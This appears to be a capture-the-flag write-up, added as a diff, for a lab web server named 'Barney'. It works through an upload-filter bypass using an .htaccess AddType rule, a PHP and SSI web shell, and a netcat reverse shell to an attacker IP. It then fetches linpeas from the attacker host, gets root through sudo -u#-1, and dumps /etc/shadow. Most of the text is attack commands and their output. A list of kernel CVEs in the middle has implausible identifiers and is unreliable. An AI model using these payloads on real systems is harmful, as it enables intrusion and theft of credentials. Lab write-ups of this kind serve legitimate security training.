@@ -1,0 +1,307 @@
+BARNEY flag(3:other, 2:system, env, root) IP: 10.0.1.2
+
+Try to scan nmap but it uses only port 80
+
+I use curl to get the web
+$ curl 10.0.1.2
+<html>
+<title>Secure beer upload testing environment</title>
+<body>
+  <strong> Secure file upload module </strong>
+  <p> Please choose a file to upload (php files are not accepted) and press submit to upload the file.</p>
+  <br/>
+<br/>
+<form method="post" enctype="multipart/form-data">
+    File: <input type="file" name="file_upload">
+    <input type="submit">
+</form>
+
+<!-- ETSCTF_c1245bbaebb69e0bbe90eed19c76cb30 -->
+# I found a flag here that comment in the frontend
+
+
+I scan the ip using gobuster:
+$ gobuster dir \
+-u http://10.0.1.2/ \
+-w /usr/share/seclists/Discovery/Web-Content/common.txt \
+-x php,txt,html,bak,conf
+===============================================================
+Gobuster v3.8.2
+by OJ Reeves (@TheColonial) & Christian Mehlmauer (@firefart)
+===============================================================
+[+] Url:                     http://10.0.1.2/
+[+] Method:                  GET
+[+] Threads:                 10
+[+] Wordlist:                /usr/share/seclists/Discovery/Web-Content/common.txt
+[+] Negative Status codes:   404
+[+] User Agent:              gobuster/3.8.2
+[+] Extensions:              php,txt,html,bak,conf
+[+] Timeout:                 10s
+===============================================================
+Starting gobuster in directory enumeration mode
+===============================================================
+.hta                 (Status: 403) [Size: 273]
+.hta.php             (Status: 403) [Size: 273]
+.hta.txt             (Status: 403) [Size: 273]
+.htaccess            (Status: 403) [Size: 273]
+.htaccess.php        (Status: 403) [Size: 273]
+.htaccess.txt        (Status: 403) [Size: 273]
+.htaccess.html       (Status: 403) [Size: 273]
+.htaccess.bak        (Status: 403) [Size: 273]
+.htaccess.conf       (Status: 403) [Size: 273]
+.htpasswd            (Status: 403) [Size: 273]
+.htpasswd.php        (Status: 403) [Size: 273]
+.hta.bak             (Status: 403) [Size: 273]
+.htpasswd.html       (Status: 403) [Size: 273]
+.htpasswd.bak        (Status: 403) [Size: 273]
+.htpasswd.conf       (Status: 403) [Size: 273]
+.hta.conf            (Status: 403) [Size: 273]
+.hta.html            (Status: 403) [Size: 273]
+.htpasswd.txt        (Status: 403) [Size: 273]
+# This is the exposed endpoint I found the .hmcaccess but the php file is blocking so I will add a .hmca to upload a .hmca
+
+
+using this technique you can upload a file even the php is blocked
+
+POST
+Content-Type: text/plain
+
+AddType application/x-httpd-php .hmca
+# after this you can upload .hmca
+
+Then I upload a file .hmca with a code with
+<php passthru($_GET(['hmca']); ?>
+# now this is uploaded successfully and you can access it in the /exploit.hmca but you can't use hmca=ls or something
+because instead of that the response is the code inside in the exploit.hmca but I can't execute a code so we gonna use a
+new technique to use RCE
+
+we gonna upload a .shtml in the repeater with this kind of code
+< - -#exec cmd="..." - - >
+and the response is now ok
+
+then I try to execute reverse shell:
+$ nc -nlvp 443			# for attacker
+< - -#exec cmd="/bin/nc 10.10.0.19 443 -e /bin/bash" - - >	# for the victim post and now get in the burpsuite or
+any other browser
+
+I use ls to find a new flag in ETSCTF.html
+
+Ill inspect the server version in this is what I found Debian 6.1.192-3 this is a vulnerability
+CVE-2026-98232: A stack information disclosure flaw in scsi_mode_select() where an out-of-bounds read could expose stack contents. ⁠
+CVE-2026-99362: A slab-out-of-bounds write error in nfsd4_sequence() allowing clients to write past slot boundaries. ⁠
+CVE-2026-99288: A kernel panic/crash in TCP established socket lookups (inet) due to unhashed socket references. ⁠
+CVE-2026-98775: A use-after-free error in nitro_enclaves during SLOT_ALLOC failures. ⁠
+CVE-2026-97613: A missing reservation for CQ slots in the mana network driver. ⁠
+
+When I try to clear it there something suspiciouse error I found. so first I go to dev/null to activate the current user.
+$ script /dev/null -qc bash
+www-data@barney:/var/www/html$ ls
+ls
+ETSCTF.html  index.php	shell.shtml
+www-data@barney:/var/www/html$ clear
+clear
+TERM environment variable not set.
+So as you can see we found an error in term
+
+So now I export a term
+www-data@barney:/var/www/html$ export TERM=xterm
+so now we can clear it hahahaha.
+but the /etc/shadow still denied my request to read it. what I will gonna do
+
+so we gonna download linpeas.sh for privilege escalation. I will download linpeas and copy to the server by getting the linpeas
+on my computer
+$ wget https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh
+$ sudo python -m http.server 80
+so here this here I downloaded linpeas and start a server now in the victim server
+$ curl http://10.10.0.19/linpeas.sh -o linpeas.sh; chmod +x linpeas.sh; bash linpeas.sh
+
+
+So here if we can encounter this one error in the sudo:
+www-data@barney:/var/www/html$ sudo -l
+sudo -l
+User www-data may run the following commands on barney:
+    (ALL, !root) NOPASSWD: ALL
+www-data@barney:/var/www/html$ sudo -l -h dev.test.local
+sudo -l -h dev.test.local
+User www-data may run the following commands on dev:
+    (ALL, !root) NOPASSWD: ALL
+www-data@barney:/var/www/html$ sudo -h dev.test.local -i
+sudo -h dev.test.local -i
+
+We trust you have received the usual lecture from the local System
+Administrator. It usually boils down to these three things:
+
+    #1) Respect the privacy of others.
+    #2) Think before you type.
+    #3) With great power comes great responsibility.
+
+Password: beer
+
+Sorry, try again.
+Password: 
+
+Sorry, try again.
+Password: 
+
+sudo: 3 incorrect password attempts
+www-data@barney:/var/www/html$ 
+We can use a new technique
+
+I got an error typo hahahha but now I am in root using this command:
+
+www-data@barney:/var/www/html$ sudo -u#-l /bin/bash
+sudo -u#-l /bin/bash
+sudo: unknown user: #-l
+sudo: unable to initialize policy plugin
+www-data@barney:/var/www/html$ sudo -u#-1 /bin/bash
+sudo -u#-1 /bin/bash
+root@barney:/var/www/html# ls
+ls
+ETSCTF.html  index.php	linpeas.sh  shell.shtml
+root@barney:/var/www/html# id
+id
+uid=0(root) gid=33(www-data) groups=33(www-data)
+root@barney:/var/www/html# 
+As you can see now I am in the root base in the uid=0(root)
+
+
+
+I am so confused and annoyed so I inspect the root folder and I found the ETSCTF so I read it then
+this is what I found inside:
+root@barney:/var/www/html# pwd
+pwd
+/var/www/html
+root@barney:/var/www/html# cd ..
+cd ..
+root@barney:/var/www# ls
+ls
+html
+root@barney:/var/www# cd ..
+cd ..
+root@barney:/var# ls
+ls
+backups  cache	lib  local  lock  log  mail  opt  run  spool  tmp  www
+root@barney:/var# cd ..
+cd ..
+root@barney:/# ls -la /
+ls -la /
+total 84
+drwxr-xr-x   1 root root 4096 Dec  7 01:26 .
+drwxr-xr-x   1 root root 4096 Dec  7 01:26 ..
+-rwxr-xr-x   1 root root    0 Dec  7 01:26 .dockerenv
+drwxr-xr-x   1 root root 4096 Nov 11  2019 bin
+drwxr-xr-x   2 root root 4096 Aug 30  2019 boot
+drwxr-xr-x   5 root root  360 Dec  7 01:26 dev
+-rwx------   1 root root  487 Oct 16  2019 entrypoint.sh
+drwxr-xr-x   1 root root 4096 Dec  7 01:26 etc
+drwxr-xr-x   1 root root 4096 Nov 11  2019 home
+drwxr-xr-x   1 root root 4096 Oct 17  2019 lib
+drwxr-xr-x   2 root root 4096 Oct 14  2019 lib64
+drwxr-xr-x   2 root root 4096 Oct 14  2019 media
+drwxr-xr-x   2 root root 4096 Oct 14  2019 mnt
+drwxr-xr-x   2 root root 4096 Oct 14  2019 opt
+dr-xr-xr-x 138 root root    0 Dec  7 01:26 proc
+drwx------   1 root root 4096 Nov 11  2019 root
+drwxr-xr-x   1 root root 4096 Nov 11  2019 run
+drwxr-xr-x   1 root root 4096 Oct 17  2019 sbin
+drwxr-xr-x   2 root root 4096 Oct 14  2019 srv
+dr-xr-xr-x  13 root root    0 Dec  7 01:26 sys
+drwxrwxrwt   1 root root 4096 Dec  7 02:24 tmp
+drwxr-xr-x   1 root root 4096 Oct 14  2019 usr
+drwxr-xr-x   1 root root 4096 Oct 17  2019 var
+root@barney:/# ls -la root
+ls -la root
+total 24
+drwx------ 1 root root 4096 Nov 11  2019 .
+drwxr-xr-x 1 root root 4096 Dec  7 01:26 ..
+drwxr-xr-x 3 root root 4096 Nov 11  2019 .ansible
+-rw-r--r-- 1 root root  570 Jan 31  2010 .bashrc
+-rw-r--r-- 1 root root  148 Aug 17  2015 .profile
+-rw-r--r-- 1 root root   40 Nov 11  2019 ETSCTF
+root@barney:/# cd ETSCTF
+cd ETSCTF
+bash: cd: ETSCTF: No such file or directory
+root@barney:/# ls
+ls
+bin   dev	     etc   lib	  media  opt   root  sbin  sys	usr
+boot  entrypoint.sh  home  lib64  mnt	 proc  run   srv   tmp	var
+root@barney:/# cd root
+cd root
+root@barney:/root# ls
+ls
+ETSCTF
+root@barney:/root# cd ETSCTF
+cd ETSCTF
+bash: cd: ETSCTF: Not a directory
+root@barney:/root# cat ETSCTF
+cat ETSCTF
+ETSCTF_2839afd94520ddaa1ed50c4d3b6b046a
+root@barney:/root# 
+
+
+and also after I gaining a root you can easily read the shadow by using this command:
+root@barney:/var/www/html# ls
+ls
+ETSCTF.html  index.php	linpeas.sh  shell.shtml
+root@barney:/var/www/html# cat /etc/shadow
+cat /etc/shadow
+root:*:18183:0:99999:7:::
+daemon:*:18183:0:99999:7:::
+bin:*:18183:0:99999:7:::
+sys:*:18183:0:99999:7:::
+sync:*:18183:0:99999:7:::
+games:*:18183:0:99999:7:::
+man:*:18183:0:99999:7:::
+lp:*:18183:0:99999:7:::
+mail:*:18183:0:99999:7:::
+news:*:18183:0:99999:7:::
+uucp:*:18183:0:99999:7:::
+proxy:*:18183:0:99999:7:::
+www-data:*:18183:0:99999:7:::
+backup:*:18183:0:99999:7:::
+list:*:18183:0:99999:7:::
+irc:*:18183:0:99999:7:::
+gnats:*:18183:0:99999:7:::
+nobody:*:18183:0:99999:7:::
+_apt:*:18183:0:99999:7:::
+ETSCTF:ETSCTF_7b0be7d449793574873e382cde904d95:18211:0:99999:7:::
+
+
+Now for finding the env got confused beacause using the command env, printenv no flag has been displayed
+but there is a hind that env is located in the /usr/bin/env so I go to that file and found the file flag
+root@barney:/root# which env
+which env
+/usr/bin/env
+root@barney:/root# cd /usr/bin/env
+cd /usr/bin/env
+bash: cd: /usr/bin/env: Not a directory
+root@barney:/root# ls
+ls
+ETSCTF
+root@barney:/root# cat ETSCTF
+cat ETSCTF
+ETSCTF_2839afd94520ddaa1ed50c4d3b6b046a
+root@barney:/root# 
+
+
+gotcha | headshot
+
+
+
+
+
+
+
+flag found in:
+1 /etc/passwd
+2 index.php
+1 ETSCTF.html
+1 /etc/shadow
+1 /root/file
+1 /usr/bin/env
+
+
+
+
+
+
